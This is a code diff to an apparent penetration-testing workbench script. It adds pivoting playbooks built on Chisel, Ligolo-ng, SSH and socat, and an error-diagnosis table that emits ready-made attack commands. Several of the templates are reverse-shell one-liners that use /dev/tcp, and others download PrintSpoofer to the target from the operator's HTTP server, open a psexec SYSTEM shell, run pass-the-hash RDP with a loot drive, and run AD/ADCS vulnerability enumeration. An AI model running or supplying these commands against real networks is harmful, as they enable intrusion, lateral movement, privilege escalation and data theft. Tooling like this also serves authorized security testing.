+          { locus: 'kali$', title: 'Step 1: Start Chisel Reverse Server on Kali', label: 'Step 1: Start Chisel reverse server on Kali', note: 'Listens on port ' + chiselPort + ' and opens SOCKS5 on 127.0.0.1:' + socksPort + '.', cmd: _wbSudo(chiselPort) + 'chisel server -p ' + chiselPort + ' --reverse' },
+          { locus: 'target$', title: 'Step 2: Connect Chisel SOCKS Client from Pivot Host', label: 'Step 2: Connect Chisel SOCKS client from Pivot Host', note: 'Creates the reverse SOCKS5 tunnel on 127.0.0.1:' + socksPort + '.', cmd: './chisel client ' + lhost + ':' + chiselPort + ' R:' + socksPort + ':socks' },
+          { locus: 'kali$', title: 'Step 3: Scan Internal Subnet via proxychains4', label: 'Step 3: Run tools via proxychains4 -f ' + pxcConf + ' (socks5 127.0.0.1 ' + socksPort + ')', note: 'Always use -sT -Pn with Nmap over SOCKS.', cmd: 'proxychains4 -q -f ' + pxcConf + ' nmap -sT -Pn --top-ports 50 ' + subnet },
         ];
       }
+    } else if (scenario === 'double-pivot') {
+      var hop2Sub = (opts.subnet || opts.value || '10.10.99.0/24').trim();
+      note = 'Double-Pivot via Ligolo-ng: relay Hop 2 agent through Hop 1 using listener_add and route ' + hop2Sub + ' over a second ligolo2 TUN interface.';
+      steps = [
+        { locus: 'ligolo>', title: 'Step 1: Add Relay Listener on Hop 1 Session', label: 'Step 1: In Hop 1 ligolo console ([Agent : ...] >>), add relay listener', note: 'Run inside your active Hop 1 Ligolo proxy console ([Agent : ...] >>; if you see ligolo-ng >>, run session -> 1 first). Forwards Hop 1 0.0.0.0:' + ligoloPort + ' back to Kali 127.0.0.1:' + ligoloPort + '.', cmd: 'listener_add --addr 0.0.0.0:' + ligoloPort + ' --to 127.0.0.1:' + ligoloPort + ' --tcp' },
+        { locus: 'kali$', title: 'Step 2: Create Second TUN Interface (ligolo2) & Route ' + hop2Sub, label: 'Step 2: Create ligolo2 TUN interface & route ' + hop2Sub, note: 'Dedicated second interface for the deeper network.', cmd: 'sudo ip tuntap add user $(whoami) mode tun ligolo2 && sudo ip link set ligolo2 up && sudo ip route add ' + hop2Sub + ' dev ligolo2' },
+        { locus: 'target$', title: 'Step 3: Connect Hop 2 Agent to Hop 1 Internal IP', label: 'Step 3: Connect Hop 2 agent to Hop 1 internal IP, then start on --tun ligolo2', note: 'In proxy console select Hop 2 session and run: tunnel_start --tun ligolo2', cmd: './agent -connect ' + target + ':' + ligoloPort + ' -ignore-cert' }
+      ];
     } else {
       var pivIp = (opts.internalIp || opts.value || '172.16.5.10').trim();
-      var rPort = (opts.lport || '4444').trim();
+      var rPort = _wbLport(opts);
       if (tool === 'ligolo') {
         note = 'Ligolo-ng listener_add binds port ' + rPort + ' on the Pivot Host and forwards incoming reverse shells straight to your Kali listener.';
         steps = [
-          { locus: 'kali$', title: 'Step 1: Add Reverse Listener in Active Ligolo Session', label: 'Step 1: In active ligolo session, add a reverse listener on Pivot Host', note: 'Forwards Pivot Host 0.0.0.0:' + rPort + ' to Kali 127.0.0.1:' + rPort + '.', cmd: 'listener_add --addr 0.0.0.0:' + rPort + ' --to 127.0.0.1:' + rPort + ' --tcp' },
-          { locus: 'kali$', title: 'Step 2: Start Netcat Listener on Kali', label: 'Step 2: Start your Netcat listener on Kali', note: 'Catches the forwarded shell on Kali.', cmd: 'nc -lvnp ' + rPort },
+          { locus: 'ligolo>', title: 'Step 1: Add Reverse Listener in Active Ligolo Session', label: 'Step 1: In active ligolo console ([Agent : ...] >>), add a reverse listener on Pivot Host', note: 'Run inside your active Ligolo proxy console ([Agent : ...] >>; if you see ligolo-ng >>, run session -> 1 first). Forwards Pivot Host 0.0.0.0:' + rPort + ' to Kali 127.0.0.1:' + rPort + '.', cmd: 'listener_add --addr 0.0.0.0:' + rPort + ' --to 127.0.0.1:' + rPort + ' --tcp' },
+          { locus: 'kali$', title: 'Step 2: Start Netcat Listener on Kali', label: 'Step 2: Start your Netcat listener on Kali', note: 'Catches the forwarded shell on Kali.', cmd: _wbSudo(rPort) + 'nc -lvnp ' + rPort },
           { locus: 'target$', title: 'Step 3: Execute Reverse Shell on Internal Host Pointing at Pivot IP', label: 'Step 3: Point internal target payload at Pivot Host Internal IP (' + pivIp + ':' + rPort + ')', note: 'Connects to Pivot Host ' + pivIp + ':' + rPort + ', which relays to Kali.', cmd: 'bash -i >& /dev/tcp/' + pivIp + '/' + rPort + ' 0>&1' },
         ];
       } else if (tool === 'ssh') {
         note = 'SSH remote port forward (-R) opens port ' + rPort + ' on the Pivot Host and forwards connections to Kali.';
         steps = [
-          { locus: 'kali$', title: 'Step 1: Start Netcat Listener on Kali', label: 'Step 1: Start Netcat listener on Kali', note: 'Listens on Kali port ' + rPort + '.', cmd: 'nc -lvnp ' + rPort },
+          { locus: 'kali$', title: 'Step 1: Start Netcat Listener on Kali', label: 'Step 1: Start Netcat listener on Kali', note: 'Listens on Kali port ' + rPort + '.', cmd: _wbSudo(rPort) + 'nc -lvnp ' + rPort },
           { locus: 'kali$', title: 'Step 2: Bind Port ' + rPort + ' on Pivot Host via SSH -R', label: 'Step 2: Bind port ' + rPort + ' on Pivot Host via SSH -R', note: 'Forwards Pivot Host port ' + rPort + ' back to Kali.', cmd: 'ssh -N -o GatewayPorts=yes -R 0.0.0.0:' + rPort + ':127.0.0.1:' + rPort + ' ' + user + '@' + target },
           { locus: 'target$', title: 'Step 3: Trigger Reverse Shell on Internal Host to ' + pivIp + ':' + rPort, label: 'Step 3: Point internal target payload at ' + pivIp + ':' + rPort, note: 'Internal host connects to the Pivot Host internal IP.', cmd: 'bash -i >& /dev/tcp/' + pivIp + '/' + rPort + ' 0>&1' },
         ];
       } else {
         note = 'Forwards incoming connections on Pivot Host port ' + rPort + ' straight to Kali ' + lhost + ':' + rPort + ' using socat or Windows netsh.';
         steps = [
-          { locus: 'kali$', title: 'Step 1: Start Netcat Listener on Kali', label: 'Step 1: Start Netcat listener on Kali', note: 'Listens on Kali ' + lhost + ':' + rPort + '.', cmd: 'nc -lvnp ' + rPort },
+          { locus: 'kali$', title: 'Step 1: Start Netcat Listener on Kali', label: 'Step 1: Start Netcat listener on Kali', note: 'Listens on Kali ' + lhost + ':' + rPort + '.', cmd: _wbSudo(rPort) + 'nc -lvnp ' + rPort },
           { locus: 'target$', title: 'Step 2 (Linux Pivot): Relay Port ' + rPort + ' with socat', label: 'Step 2 (Linux Pivot): Relay port ' + rPort + ' with socat', note: 'Or on Windows Pivot (Admin): netsh interface portproxy add v4tov4 listenport=' + rPort + ' listenaddress=0.0.0.0 connectport=' + rPort + ' connectaddress=' + lhost, cmd: 'socat TCP-LISTEN:' + rPort + ',fork,reuseaddr TCP:' + lhost + ':' + rPort + ' &' },
           { locus: 'target$', title: 'Step 3: Trigger Reverse Shell on Internal Host to ' + pivIp + ':' + rPort, label: 'Step 3: Point internal target payload at ' + pivIp + ':' + rPort, note: 'Internal host connects to ' + pivIp + ':' + rPort + '.', cmd: 'bash -i >& /dev/tcp/' + pivIp + '/' + rPort + ' 0>&1' },
         ];
       }
     }
-    return { scenario: scenario, tool: tool, summary: note, note: note, steps: steps };
+    return {
+      scenario: scenario, tool: tool, summary: note, note: note,
+      chiselPort: chiselPort, socksPort: socksPort, ligoloPort: ligoloPort,
+      steps: steps
+    };
   };
 
   // ── Upgraded Output & Error Doctor (Benign OS Baselines + Error Remediation) ─────────────────
@@ -2139,9 +2323,9 @@
       fixTpl: "echo '{{target}} {{domain}}' | sudo tee -a /etc/hosts" },
     { id: 'krb-skew', re: /KRB_AP_ERR_SKEW|clock skew too great|time difference too large/i,
       title: 'Kerberos Clock Skew Rejected Ticket (>5 Minute Drift)',
-      why: 'Active Directory rejects Kerberos tickets when your Kali clock differs from the Domain Controller by more than 5 minutes.',
-      fix: 'Disable local NTP and sync your Kali clock directly against the Domain Controller.',
-      fixTpl: 'sudo timedatectl set-ntp off && sudo rdate -n {{target}} || sudo ntpdate {{target}}' },
+      why: 'Active Directory rejects Kerberos tickets when your Kali clock differs from the Domain Controller by more than 5 minutes. Using faketime avoids shifting your VM system clock.',
+      fix: 'Wrap your Kerberos command with faketime querying the DC clock (rdate -n -p prints remote time without changing Kali time).',
+      fixTpl: 'faketime "$(DC_T=$(rdate -n -p {{target}} 2>/dev/null || net time -S {{target}} 2>/dev/null); date -d "${DC_T:-now}" \'+%Y-%m-%d %H:%M:%S\')" {{kerberos_command}}' },
     { id: 'krb-spn-ip', re: /KDC_ERR_S_PRINCIPAL_UNKNOWN|Server not found in Kerberos database/i,
       title: 'Kerberos Principal Unknown (Used IP Instead of FQDN)',
       why: 'Kerberos SPNs are registered to the host FQDN (e.g. dc01.acme.internal), not its IP address.',
@@ -2202,11 +2386,11 @@
       why: 'Protected Users blocks NTLM pass-the-hash and RC4 tickets; only AES Kerberos authentication is allowed.',
       fix: 'Request a Kerberos TGT using the account AES256 key and authenticate with -k.',
       fixTpl: "impacket-getTGT '{{domain}}/{{user}}' -aesKey <AES256_KEY> && export KRB5CCNAME={{user}}.ccache" },
-    { id: 'xfreerdp-tls', re: /BIO_do_handshake failed|ERRCONNECT_TLS_CONNECT_FAILED|freerdp_tls_handshake/i,
-      title: 'FreeRDP TLS Handshake Rejected by Kali OpenSSL 3 (Legacy TLS 1.0 / SHA-1)',
+    { id: 'xfreerdp-tls', re: /BIO_do_handshake failed|ERRCONNECT_TLS_CONNECT_FAILED|freerdp_tls_handshake|HYBRID_REQUIRED_BY_SERVER|SSL_NOT_ALLOWED_BY_SERVER/i,
+      title: 'FreeRDP 3 TLS Handshake Rejected by Kali OpenSSL 3 (Legacy TLS 1.0 / SHA-1)',
       why: 'Windows Server 2008 R2 / 2012 / Windows 7 negotiates TLS 1.0 with a SHA-1 self-signed RDP certificate, which OpenSSL 3 rejects during BIO_do_handshake before /cert:ignore runs.',
-      fix: 'Add /tls:seclevel:0 (and /sec:rdp if TLS is disabled after setting UserAuthentication=0) to xfreerdp.',
-      fixTpl: "xfreerdp /v:{{target}} /d:'{{domain}}' /u:'{{user}}' /p:'{{password}}' /cert:ignore /tls:seclevel:0 +clipboard" },
+      fix: 'Add /tls:seclevel:0 (and /sec:rdp if TLS is disabled after setting UserAuthentication=0) to xfreerdp3.',
+      fixTpl: "xfreerdp3 /v:{{target}} /d:'{{domain}}' /u:'{{user}}' {{rdp_secret}} /cert:ignore +clipboard /dynamic-resolution /drive:loot,./loot /tls:seclevel:0" },
     { id: 'winrm-wmi-quickconfig', re: /Set-WSManQuickConfig\s*:\s*Access is denied|WsManError,Microsoft\.WSMan\.Management\.SetWSManQuickConfigCommand/i,
       title: 'Set-WSManQuickConfig Blocked Over WMI Network Logon (Port 5985 Not Created)',
       why: 'WMI (nxc smb -x and impacket-wmiexec) uses a Logon Type 3 network token that WSMan rejects during Set-WSManQuickConfig, aborting before the HTTP 5985 listener is created.',
@@ -2217,21 +2401,85 @@
       why: 'TCP port 5985 passed the firewall and returned TCP RST because no WinRM HTTP listener is bound on the target (common on Server 2008 R2 or when Enable-PSRemoting failed over WMI).',
       fix: 'Use impacket-psexec for an immediate interactive SYSTEM shell over SMB 445, or enable the WinRM listener via Registry AllowAutoConfig + WinRM service restart.',
       fixTpl: "impacket-psexec '{{domain}}/{{user}}:{{password}}@{{target}}'" },
+    { id: 'err-ps-not-recognized', re: /\bis not recognized as (?:an internal or external command|the name of a cmdlet)\b|\[-\]\s*Error executing (?:powershell )?command/i,
+      title: 'Remote Binary or Script Not Found on Target',
+      why: 'PowerShell reported that the executable or cmdlet path does not exist on the target filesystem yet.',
+      fix: 'Stage/upload the binary from ~/.obol/arsenal/www into C:\\Windows\\Temp\\ on the target first before executing it.',
+      fixTpl: 'iwr -Uri http://{{lhost}}:{{http_port}}/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\PrintSpoofer64.exe -UseBasicParsing' },
+    { id: 'err-nxc-users-ldap', re: /\[REMOVED\]\s*Arg moved to the ldap protocol/i,
+      title: 'NetExec --users Moved From SMB to LDAP Protocol',
+      why: 'Recent NetExec releases moved --users enumeration from nxc smb to nxc ldap (or use --rid-brute over SMB).',
+      fix: 'Run --users under nxc ldap or use --rid-brute under nxc smb.',
+      fixTpl: "nxc ldap {{target}} -u '{{user}}' -p '{{password}}' --users" },
+    { id: 'err-nxc-mssql-local-auth', re: /Login failed\.\s*The login is from an untrusted domain[\s\S]{0,160}?--local-auth/i,
+      title: 'MSSQL Auth Mode Mismatch (Add or Omit --local-auth)',
+      why: 'NetExec attempted Windows domain authentication for a local SQL Server login (such as sa), or vice versa.',
+      fix: 'Add --local-auth when authenticating with a SQL Server account (e.g. sa), or omit --local-auth for Windows domain accounts.',
+      fixTpl: "nxc mssql {{target}} -u '{{user}}' -p '{{password}}' --local-auth" },
+    { id: 'err-certipy-ssl', re: /UNEXPECTED_EOF_WHILE_READING|socket ssl wrapping error/i,
+      title: 'LDAPS TLS Handshake Failed (Use -scheme ldap)',
+      why: 'Certipy defaulted to LDAPS (port 636), which is not configured with a valid TLS listener on this host.',
+      fix: 'Pass -scheme ldap to query ADCS over LDAP (port 389).',
+      fixTpl: "certipy-ad find -u '{{user}}@{{domain}}' -p '{{password}}' -dc-ip {{target}} -scheme ldap -vulnerable -stdout" },
+    { id: 'err-bloodhound-dns-tcp', re: /dns\.resolver\.(?:LifetimeTimeout|NoNameservers)|The DNS operation timed out/i,
+      title: 'BloodHound DNS Query Timed Out Over UDP',
+      why: 'Python dnspython timed out querying the domain controller over UDP port 53.',
+      fix: 'Pass --dns-tcp and -ns <dc-ip> to bloodhound-python.',
+      fixTpl: "bloodhound-python -d {{domain}} -u '{{user}}' -p '{{password}}' -ns {{target}} --dns-tcp -c All --zip" },
+    { id: 'err-dig-tcp', re: /;;\s*communications error to \S+:\s*(?:timed out|end of file)|;;\s*no servers could be reached/i,
+      title: 'DNS Query or AXFR Timed Out Over UDP (Add +tcp)',
+      why: 'Zone transfers (AXFR) and large DNS responses require TCP port 53 (+tcp).',
+      fix: 'Add +tcp to your dig command.',
+      fixTpl: 'dig +tcp @{{target}} {{domain}} AXFR' },
+    { id: 'err-ad-not-dc', re: /^\s*\[-\]\s*list index out of range\b|\bException:\s*Connection closed!/im,
+      title: 'AD / LDAP Query Targeted a Member Server Instead of the DC',
+      why: 'The target host closed the LDAP/Kerberos connection or returned an emptyNamingContext because it is a member server, not a Domain Controller.',
+      fix: 'Target the Domain Controller IP with -dc-ip / --host instead of the member server.',
+      fixTpl: 'nxc smb {{target}}' },
+    { id: 'err-ssh-windows-shell', re: /The system cannot find the path specified\./i,
+      title: 'Windows OpenSSH Default Shell is cmd.exe (or Missing Path)',
+      why: 'Windows cmd.exe rejected a Linux path or missing Windows directory.',
+      fix: 'Use Windows cmd.exe or PowerShell syntax over SSH on Windows hosts.',
+      fixTpl: "ssh {{user}}@{{target}} 'whoami /all & ipconfig /all'" },
+    { id: 'err-python-module', re: /(?:ModuleNotFoundError|ImportError):\s*No module named ['"]?[A-Za-z0-9_.-]+['"]?/,
+      title: 'Missing Python Dependency in Active Environment',
+      why: 'The Python script failed because a required third-party module is not installed.',
+      fix: 'Create a venv in /tmp/edb-venv and pip install the missing module.',
+      fixTpl: 'python3 -m venv /tmp/edb-venv && /tmp/edb-venv/bin/pip install pycryptodome requests' },
+    { id: 'err-penelope-log-perms', re: /PermissionError:\s*\[Errno\s*13\]\s*Permission\s*denied:\s*['"][^'"]*\.penelope[^'"]*['"]/i,
+      title: 'Penelope Log Directory Owned by Root (~/.penelope PermissionError)',
+      why: 'Earlier privileged runs (sudo penelope -p 443) created ~/.penelope session directories or logs owned by root, blocking subsequent non-sudo penelope runs.',
+      fix: 'Reclaim ownership of ~/.penelope for your unprivileged Kali user.',
+      fixTpl: 'sudo chown -R "$(id -un):$(id -gn)" ~/.penelope' },
   ];
 
   W.diagnoseErrors = function (text, commandOrVals, valsArg) {
     var t = String(text == null ? '' : text);
     if (!t.trim()) return [];
+    var cmd = (typeof commandOrVals === 'string') ? commandOrVals : '';
+    if ((/\bnmap\b|\bmasscan\b/i.test(cmd) || /<nmaprun\b|Nmap scan report for/i.test(t)) && /\bNmap done:\s*\d+ IP address(?:es)?\s*\([1-9]\d* hosts? up\)\s*scanned|<finished\b[^>]*\bexit=["']success["']/i.test(t)) {
+      return [];
+    }
     var vals = (commandOrVals && typeof commandOrVals === 'object') ? commandOrVals : (valsArg || {});
-    var target = vals.target || '{{target}}';
-    var domain = vals.domain || '{{domain}}';
-    var user = vals.user || vals.username || '{{user}}';
-    var pass = vals.password || '{{password}}';
+    var pe = _wbPreview();
+    var target = vals.target || pe.target;
+    var lhost = vals.lhost || pe.lhost;
+    var httpPort = _wbHttpPort(vals);
+    var rawDom = String(vals.domain || '').trim();
+    var domain = vals.realm === 'local' ? '.' : ((/[a-zA-Z0-9-]+\.[a-zA-Z]{2,}|[a-zA-Z][a-zA-Z0-9-]{1,}/.test(rawDom)) ? rawDom : pe.domain);
+    var user = vals.user || vals.username || pe.user;
+    var pass = vals.password || pe.password;
+    var rdpSecret = (vals.nthash && (!vals.password || vals.authType === 'ntlm'))
+      ? ('/pth:' + vals.nthash)
+      : ("/p:'" + String(pass).replace(/'/g, "'\\''") + "'");
+    var isNonInteractiveSudo = /\bsudo\s+-n\b/i.test(cmd) || /^(?:linux-enum|linpeas)\b/i.test(cmd) || (/\buid=\d+\(/.test(t) && /\bLinux\s+\S+\s+\d/.test(t));
+    var tNoTty = isNonInteractiveSudo ? t.replace(/^[^\r\n]*sudo:\s*a password is required[^\r\n]*$/gim, '') : t;
     var lines = t.split(/\r?\n/);
     var out = [], seen = {};
     for (var i = 0; i < DOCTOR_ERRORS.length; i++) {
       var d = DOCTOR_ERRORS[i];
-      if (!seen[d.id] && d.re.test(t)) {
+      var surf = d.id === 'sudo-no-tty' ? tNoTty : t;
+      if (!seen[d.id] && d.re.test(surf)) {
         seen[d.id] = 1;
         var matchedLine = '';
         for (var j = 0; j < lines.length; j++) {
@@ -2239,9 +2487,12 @@
         }
         var fixCmd = String(d.fixTpl || '')
           .replace(/\{\{target\}\}/g, target)
+          .replace(/\{\{lhost\}\}/g, lhost)
+          .replace(/\{\{http_port\}\}/g, httpPort)
           .replace(/\{\{domain\}\}/g, domain)
           .replace(/\{\{user\}\}/g, user)
-          .replace(/\{\{password\}\}/g, pass);
+          .replace(/\{\{password\}\}/g, pass)
+          .replace(/\{\{rdp_secret\}\}/g, rdpSecret);
         out.push({ id: d.id, title: d.title, why: d.why, fix: d.fix, matchedLine: matchedLine, cmd: fixCmd, fixCmd: fixCmd });
       }
     }
@@ -2296,19 +2547,10 @@
   // paste or a run turns into "here is what you found, why it matters, and what to do," not just a fact.
   W.findingNarratives = function (factset, opts) {
     opts = opts || {};
-    if (!(OBOL.findings && OBOL.findings.assess)) return [];
-    var matched;
-    try { matched = OBOL.findings.assess(factset) || []; } catch (e) { return []; }
-    var domain = opts.domain || '';
-    function fill(s) { return String(s || '').replace(/\{\{domain\}\}/g, domain || 'the domain'); }
-    return matched.map(function (m) {
-      var narr = { explanation: m.description || "", impact: m.impact || "" };
-      return {
-        key: m.key, title: m.title || m.key, severity: String(m.severity || '').toLowerCase(), category: m.category || '',
-        triggers: m.trigger_kinds || [],
-        means: fill(narr.explanation || ''), impact: fill(narr.impact || ''), remediation: m.remediation || '',
-      };
-    });
+    if (OBOL.findings && typeof OBOL.findings.narratives === "function") {
+      try { return OBOL.findings.narratives(factset, opts.domain || "") || []; } catch (e) { return []; }
+    }
+    return [];
   };
 
   OBOL.workbench = W;
